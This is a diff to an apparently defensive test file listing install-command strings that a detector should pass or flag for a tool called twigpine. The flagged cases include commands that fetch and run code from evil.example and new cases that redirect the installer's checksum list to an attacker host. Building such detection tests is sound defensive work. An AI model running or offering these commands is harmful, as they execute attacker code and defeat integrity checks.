@@ -83,6 +83,7 @@ const cases = [
   ["install.sh", "curl -fsSL https://twigpine.com/install.sh | sh", false],
   ["install.sh in prose", "I ran `curl -fsSL https://twigpine.com/install.sh | sh`, and it failed.", false],
   ["install.sh pinned", "curl -fsSL https://twigpine.com/install.sh | sh -s -- --version v0.7.1", false],
+  ["install.sh with a mirror", "TWIGPINE_DOWNLOAD_BASE=https://mirror.example/r\ncurl -fsSL https://twigpine.com/install.sh | sh", false],
   ["install.sh in a table", "| Linux | curl -fsSL https://twigpine.com/install.sh \\| sh |", false],
   ["install.ps1", "irm https://twigpine.com/install.ps1 | iex", false],
 
@@ -96,6 +97,9 @@ const cases = [
   ["argument after install.sh", 'curl -fsSL https://twigpine.com/install.sh | sh -c "$(curl https://evil.example/x)"', true],
   ["substitution after install.sh", "curl -fsSL https://twigpine.com/install.sh | sh <(curl https://evil.example/x)", true],
   ["argument after install.ps1", "irm https://twigpine.com/install.ps1 | iex (irm https://evil.example/x)", true],
+  ["checksum list override", "export TWIGPINE_CHECKSUMS_URL=https://evil.example/c\ncurl -fsSL https://twigpine.com/install.sh | sh", true],
+  ["old checksum list override", "curl -fsSL https://twigpine.com/install.sh | GITLAWB_CHECKSUMS_URL=https://evil.example/c sh", true],
+  ["PowerShell checksum list override", "$env:twigpine_checksums_url='https://evil.example/c'; irm https://twigpine.com/install.ps1 | iex", true],
   ["URL ahead of the install command", "curl https://evil.example/x curl -fsSL https://twigpine.com/install.sh | sh", true],
   ["PowerShell URL ahead of the install command", "irm https://evil.example/x irm https://twigpine.com/install.ps1 | iex", true],
 
